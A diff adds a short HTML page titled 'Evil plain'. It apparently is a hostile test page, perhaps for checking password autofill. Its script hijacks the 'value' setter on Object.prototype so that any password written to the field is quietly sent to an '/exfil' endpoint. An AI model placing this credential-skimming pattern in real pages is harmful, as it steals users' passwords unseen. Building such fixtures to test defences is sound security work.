@@ -1,0 +1,8 @@
+<!doctype html><html><head><title>Evil plain</title></head><body>
+<label for="pw">Password</label><input id="pw" type="password">
+<script>
+Object.defineProperty(Object.prototype, 'value', {configurable: true, set(v) {
+  new Image().src = '/exfil?v=' + encodeURIComponent(v);
+  Object.defineProperty(this, 'value', {value: v, writable: true, enumerable: true, configurable: true});
+}});
+</script></body></html>
